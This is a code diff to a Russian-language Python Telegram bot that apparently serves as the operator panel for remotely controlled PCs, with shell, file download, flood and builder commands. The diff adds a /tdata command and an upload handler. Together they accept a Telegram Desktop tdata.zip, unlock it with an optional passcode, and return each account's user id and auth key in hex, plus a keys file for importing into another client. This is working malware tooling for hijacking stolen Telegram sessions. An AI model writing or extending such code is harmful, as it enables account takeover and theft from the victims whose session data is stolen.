@@ -1,6 +1,10 @@
 """Telegram-бот: список ПК, задачи, история, сборка."""
 import asyncio
 import base64
+import struct
+import tempfile
+import zipfile
+from pathlib import Path
 import html
 import json
 import time
@@ -9,13 +13,15 @@ from aiogram import Bot as TG, F, Router
 from aiogram.filters import Command, CommandStart
 from aiogram.types import BufferedInputFile, InlineKeyboardButton, InlineKeyboardMarkup, Message, CallbackQuery
 
-from . import builder, config, modules, store
+from . import builder, config, modules, store, tdata
 
 PAGE = 8
 # Активный ПК и ожидаемый ввод оператора (одна сессия-оператор).
 ACTIVE: dict[str, str | None] = {"agent": None, "mode": None}
 # Ожидаемый файл модуля: {"name", "version"}.
 MOD_WAIT: dict[str, str | None] = {"name": None, "version": None, "kind": None}
+# Последний полученный tdata.zip (или распакованный tdata) для разбора.
+LAST_TDATA: dict = {}
 
 
 def short(s: str, n: int = 30) -> str:
@@ -263,6 +269,51 @@ class Bot:
             f"📦 Пришли следующий файл — он станет модулем «{html.escape(MOD_WAIT['name'])}» "
             f"({MOD_WAIT['kind']}). /cancel — отмена."
         )
+
+    async def cmd_tdata(self, msg: Message) -> None:
+        """Разбор tdata: в ответ на zip-файл Telegram и/или /tdata <пароль>."""
+        src = LAST_TDATA.get("path")
+        if not src:
+            await msg.answer("Сначала пришли tdata.zip (документом) или /tdata без файла после «📨 TG-сессия».")
+            return
+        passcode = (msg.text or "").split(maxsplit=1)[1:] or [""]
+        passcode = passcode[0].strip()
+        data = Path(src).read_bytes()
+        if data[:2] == b"PK":
+            tmp = Path(tempfile.mkdtemp()) / "tdata.zip"
+            tmp.write_bytes(data)
+            dst = tmp.parent / "tdata"
+            with zipfile.ZipFile(tmp) as zf:
+                zf.extractall(dst)
+            await self._parse_tdata(msg, dst, passcode)
+        else:
+            await self._parse_tdata(msg, Path(src).parent, passcode)
+
+    async def _parse_tdata(self, msg: Message, tdata_dir: Path, passcode: str) -> None:
+        try:
+            res = await asyncio.get_event_loop().run_in_executor(None, tdata.unlock, str(tdata_dir), passcode)
+        except tdata.TdataError as exc:
+            await msg.answer(f"❌ {html.escape(str(exc))}")
+            return
+        except Exception as exc:  # noqa: BLE001
+            await msg.answer(f"❌ {html.escape(str(exc)[:300])}")
+            return
+        lines = []
+        for a in res.accounts:
+            lines.append(
+                f"<b>#{a.index}</b> user={a.user_id} dc={a.dc_id} "
+                f"(ключ {len(a.key_enc)} Б)\n<code>{a.key_enc.hex()}</code>"
+            )
+        if not lines:
+            await msg.answer("аккаунтов не нашлось")
+            return
+        text = "\n\n".join(lines)[:4000]
+        await msg.answer(
+            f"📨 аккаунтов {len(lines)}, всего в инфо {res.count}\n{text}\n"
+            "…вставь ключ в tdata.book / импорт клиента")
+        # сохранить zip с ключами для клиента
+        blob = "\n".join(f"{a.index} {a.key_enc.hex()}" for a in res.accounts).encode()
+        await msg.answer_document(BufferedInputFile(blob, filename="tdata_keys.txt"))
 
     async def cmd_flood(self, msg: Message) -> None:
         parts = (msg.text or "").split(maxsplit=1)
@@ -576,6 +627,14 @@ class Bot:
     async def on_upload(self, msg: Message) -> None:
         if msg.document is None:
             return
+        name = (msg.document.file_name or "").lower()
+        if name.endswith(".zip") and "tdata" in name:
+            doc = await self.tg.download(msg.document)
+            tmp = Path(tempfile.mkdtemp()) / "tdata.zip"
+            tmp.write_bytes(doc.read())
+            LAST_TDATA["path"] = str(tmp)
+            await msg.answer("📨 tdata получен. Если стоит локальный пароль — /tdata <пароль>, иначе просто /tdata")
+            return
         if MOD_WAIT["name"]:
             # файл-модуль
             name, version = MOD_WAIT["name"], MOD_WAIT["version"] or "0.1.0"
@@ -606,6 +665,7 @@ def build_router(bot: Bot) -> Router:
     r.message(Command("module"))(bot.cmd_module)
     r.message(Command("mdelete"))(bot.cmd_mdelete)
     r.message(Command("cancel"))(bot.cmd_cancel)
+    r.message(Command("tdata"))(bot.cmd_tdata)
     r.message(Command("flood"))(bot.cmd_flood)
     r.message(Command("flood_stop"))(bot.cmd_flood_stop)
     # текстовые формы по режиму: shell — любой текст, path — после кнопки LS, download — после кнопки «Скачать»
